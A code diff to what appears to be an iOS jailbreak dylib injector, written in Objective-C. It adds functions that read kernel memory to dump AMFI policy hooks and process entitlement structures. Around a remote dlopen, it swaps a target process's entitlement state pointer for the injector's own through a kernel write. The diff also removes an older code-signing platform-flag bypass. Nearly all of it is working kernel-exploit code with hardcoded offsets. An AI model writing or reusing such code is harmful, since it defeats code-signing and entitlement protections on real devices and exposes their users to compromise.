@@ -42,6 +42,135 @@ static void TCRestoreKernelBulkSession(BOOL handedBulkToDuo) {
     }
 }
 
+static uint64_t TCINormPtr(uint64_t raw) {
+    if (!raw) return 0;
+    uint64_t c42 = raw & 0x3ffffffffffULL;
+    if (c42 & 0x20000000000ULL) c42 |= ~0x3ffffffffffULL;
+    if (c42 >= 0xffff800000000000ULL && c42 != ~0ULL) return c42;
+    uint64_t c47 = raw & 0x7fffffffffffULL;
+    if (c47 & 0x400000000000ULL) c47 |= ~0x7fffffffffffULL;
+    if (c47 >= 0xffff800000000000ULL && c47 != ~0ULL) return c47;
+    uint64_t v = raw & 0x00ffffffffffffffULL;
+    if (v & 0x0000800000000000ULL) v |= 0xff00000000000000ULL;
+    if (v >= 0xfffff00000000000ULL && v != ~0ULL) return v;
+    return c42;
+}
+
+static BOOL TCRead64K(TCKernel *kernel, uint64_t address, uint64_t *value) {
+    if (value) *value = 0;
+    if (!kernel.ready || !address) return NO;
+    return [kernel readAddress:address buffer:value size:8] ||
+           [kernel readAddress:address buffer:value size:8];
+}
+
+static void TCDumpAmfiHooks(TCKernel *kernel) {
+    uint64_t slide = kernel.kernelSlide;
+    uint64_t listAddr = 0xfffffe0007e9b0c0ULL + slide;
+    uint32_t hdr[6] = {0};
+    uint64_t entriesRaw = 0;
+    if (![kernel readAddress:listAddr buffer:hdr size:sizeof(hdr)] ||
+        !TCRead64K(kernel, listAddr + 0x18, &entriesRaw)) {
+        TCTweakCoreWatcherLog(@"AMFIHOOK policy list unreadable");
+        return;
+    }
+    uint64_t entries = TCINormPtr(entriesRaw);
+    uint32_t count = hdr[2] + 1;
+    if (count > 8) count = 8;
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"AMFIHOOK list=0x%llx num=%u maxindex=%u entries=0x%llx",
+        (unsigned long long)listAddr, hdr[0], hdr[2],
+        (unsigned long long)entries]);
+    for (uint32_t i = 0; i < count; ++i) {
+        uint64_t mpcRaw = 0, nameRaw = 0, opsRaw = 0;
+        if (!TCRead64K(kernel, entries + (uint64_t)i * 8, &mpcRaw) || !mpcRaw)
+            continue;
+        uint64_t mpc = TCINormPtr(mpcRaw);
+        char name[32] = {0};
+        if (TCRead64K(kernel, mpc, &nameRaw)) {
+            uint64_t np = TCINormPtr(nameRaw);
+            if (np) (void)[kernel readAddress:np buffer:name size:sizeof(name) - 1];
+        }
+        if (!TCRead64K(kernel, mpc + 0x20, &opsRaw)) continue;
+        uint64_t ops = TCINormPtr(opsRaw);
+        if (!ops) continue;
+        const struct { const char *label; uint64_t off; } hooks[] = {
+            {"fileLV", 0x200}, {"procDebug", 0x4e8},
+            {"runCsInvalid", 0x998}, {"mapAnon", 0x9d8},
+            {"syscallUnix", 0x3e0},
+        };
+        NSMutableString *hs = [NSMutableString string];
+        for (size_t k = 0; k < sizeof(hooks) / sizeof(hooks[0]); ++k) {
+            uint64_t raw = 0;
+            if (!TCRead64K(kernel, ops + hooks[k].off, &raw)) raw = 0;
+            uint64_t norm = raw ? TCINormPtr(raw) : 0;
+            if (norm) {
+                [hs appendFormat:@" %s=0x%llx(st=0x%llx)", hooks[k].label,
+                    (unsigned long long)norm,
+                    (unsigned long long)(norm - slide)];
+            } else {
+                [hs appendFormat:@" %s=0", hooks[k].label];
+            }
+        }
+        TCTweakCoreWatcherLog([NSString stringWithFormat:
+            @"AMFIHOOK [%u] name=%s mpc=0x%llx ops=0x%llx%@",
+            i, name[0] ? name : "?", (unsigned long long)mpc,
+            (unsigned long long)ops, hs]);
+    }
+    uint8_t gate = 0;
+    if ([kernel readAddress:0xfffffe00080d768aULL + slide
+                     buffer:&gate size:1]) {
+        TCTweakCoreWatcherLog([NSString stringWithFormat:
+            @"AMFIHOOK lvOverrideGate static=0x80d768a val=%u", gate]);
+    }
+}
+
+static void TCDumpProcOSE(TCKernel *kernel, uint64_t proc, NSString *tag,
+                          uint64_t *entOut, uint64_t *stateOut) {
+    if (entOut) *entOut = 0;
+    if (stateOut) *stateOut = 0;
+    uint64_t procRO = 0, cred = 0, crRaw = 0;
+    if (!TCRead64K(kernel, proc + 0x18, &procRO)) return;
+    procRO = TCINormPtr(procRO);
+    if (!TCRead64K(kernel, procRO + 0x30, &cred)) return;
+    cred = TCINormPtr(cred);
+    if (!TCRead64K(kernel, cred + 0x78, &crRaw)) return;
+    uint64_t crLabel = TCINormPtr(crRaw);
+    uint64_t slot0 = 0;
+    if (!TCRead64K(kernel, crLabel + 8, &slot0)) return;
+    uint64_t ent = TCINormPtr(slot0);
+    if (!ent || ent < 0xffff800000000000ULL) {
+        TCTweakCoreWatcherLog([NSString stringWithFormat:
+            @"OSE %@ proc=0x%llx ro=0x%llx cred=0x%llx label=0x%llx no-ent slot0=0x%llx",
+            tag, (unsigned long long)proc, (unsigned long long)procRO,
+            (unsigned long long)cred, (unsigned long long)crLabel,
+            (unsigned long long)slot0]);
+        return;
+    }
+    uint64_t q[4] = {0};
+    (void)[kernel readAddress:ent buffer:q size:sizeof(q)];
+    uint64_t state = TCINormPtr(q[2]);
+    if (entOut) *entOut = ent;
+    if (stateOut) *stateOut = state;
+    uint8_t st[0x80] = {0};
+    BOOL stOK = state && [kernel readAddress:state buffer:st size:sizeof(st)];
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"OSE %@ ent=0x%llx vt=0x%llx rc=%llu state=0x%llx stateOK=%d",
+        tag, (unsigned long long)ent, (unsigned long long)TCINormPtr(q[0]),
+        (unsigned long long)(q[1] & 0xffffffffULL), (unsigned long long)state,
+        stOK]);
+    if (!stOK) return;
+    uint64_t w[8] = {0};
+    memcpy(w, st + 0x08, sizeof(w));
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"OSE %@ qc=%llx,%llx,%llx,%llx,%llx,%llx,%llx,%llx valid=%u plat=%u transmuted=%u blob=0x%llx",
+        tag, (unsigned long long)w[0], (unsigned long long)w[1],
+        (unsigned long long)w[2], (unsigned long long)w[3],
+        (unsigned long long)w[4], (unsigned long long)w[5],
+        (unsigned long long)w[6], (unsigned long long)w[7],
+        st[0x48], st[0x4a], st[0x4c],
+        (unsigned long long)TCINormPtr(*(uint64_t *)(st + 0x50))]);
+}
+
 @implementation TCInjector
 
 + (instancetype)shared {
@@ -136,18 +265,23 @@ static void TCRestoreKernelBulkSession(BOOL handedBulkToDuo) {
         return NO;
     }
 
-    // AMFI LV bypass: flip the dylib cs_blob's platform flag through its
-    // physmap alias so the platform target accepts the dev-signed dylib.
-    // TCCSBlobPrepareFakePlatformForDylib refuses to write if the aperture PTE
-    // is read-only. Restored after the remote dlopen attempt.
-    NSString *csSummary = nil;
-    NSError *csError = nil;
-    BOOL csPrepared = TCCSBlobPrepareFakePlatformForDylib(path, &csSummary,
-                                                          &csError);
-    TCTweakCoreWatcherLog([NSString stringWithFormat:
-        @"CSBLOB prepare %@: %@", csPrepared ? @"OK" : @"FAILED",
-        csPrepared ? (csSummary ?: @"") :
-            (csError.localizedDescription ?: @"unknown")]);
+    // The cs_blob physmap write faults in SPRR (XNU_ROZONE frames are
+    // hardware read-only through the aperture), so it stays disabled.
+    BOOL csPrepared = NO;
+    TCTweakCoreWatcherLog(@"CSBLOB platform write disabled (ROZONE SPRR)");
+
+    TCDumpAmfiHooks(kernel);
+    uint64_t selfInfoProc = 0, tgtEnt = 0, selfEnt = 0;
+    uint64_t tgtState = 0, selfState = 0;
+    TCProcessInfo *myInfo = [TCProcess.shared processForPID:getpid()];
+    selfInfoProc = myInfo.procAddress;
+    if (selfInfoProc) {
+        TCDumpProcOSE(kernel, selfInfoProc, @"self", &selfEnt, &selfState);
+    }
+    if (proc.procAddress) {
+        TCDumpProcOSE(kernel, proc.procAddress, proc.name ?: @"target",
+                      &tgtEnt, &tgtState);
+    }
 
     // The worker server is one-shot by design; give each injection its own
     // authenticated foreground worker thread.
@@ -237,6 +371,28 @@ static void TCRestoreKernelBulkSession(BOOL handedBulkToDuo) {
                     @"Target access probe failed: %@",
                     probeError.localizedDescription ?: @"unknown"]);
             }
+            uint64_t savedTgtState = 0;
+            BOOL stateSwapped = NO;
+            if (tgtEnt && tgtState && selfState) {
+                savedTgtState = tgtState;
+                uint64_t newState = selfState;
+                BOOL sw = [kernel writeBuffer:tgtEnt + 0x10
+                                         input:&newState size:8];
+                uint64_t back = 0;
+                (void)TCRead64K(kernel, tgtEnt + 0x10, &back);
+                stateSwapped = sw && back == newState;
+                TCTweakCoreWatcherLog([NSString stringWithFormat:
+                    @"OSESWAP target=0x%llx state 0x%llx->0x%llx wrote=%d back=0x%llx ok=%d",
+                    (unsigned long long)tgtEnt,
+                    (unsigned long long)savedTgtState,
+                    (unsigned long long)newState, sw,
+                    (unsigned long long)back, stateSwapped]);
+            } else {
+                TCTweakCoreWatcherLog([NSString stringWithFormat:
+                    @"OSESWAP skipped tgtEnt=0x%llx tgtState=0x%llx selfState=0x%llx",
+                    (unsigned long long)tgtEnt, (unsigned long long)tgtState,
+                    (unsigned long long)selfState]);
+            }
             uint64_t dlArgs[8] = {remoteString, 2 /* RTLD_NOW */, 0, 0, 0, 0, 0, 0};
             uint64_t handle = 0;
             ok = krw_duo_general_call_name("dlopen", dlArgs, &handle,
@@ -268,6 +424,16 @@ static void TCRestoreKernelBulkSession(BOOL handedBulkToDuo) {
                     @"Target dlopen NULL: %@", detail]);
                 if (!operationError)
                     operationError = TCInjectError(6, detail);
+            }
+            if (stateSwapped) {
+                uint64_t oldState = savedTgtState;
+                BOOL rw = [kernel writeBuffer:tgtEnt + 0x10
+                                         input:&oldState size:8];
+                uint64_t back = 0;
+                (void)TCRead64K(kernel, tgtEnt + 0x10, &back);
+                TCTweakCoreWatcherLog([NSString stringWithFormat:
+                    @"OSESWAP restore wrote=%d back=0x%llx ok=%d",
+                    rw, (unsigned long long)back, back == oldState]);
             }
             if (ok) {
                 const char *flagName = "TCHookLoadedFlag";
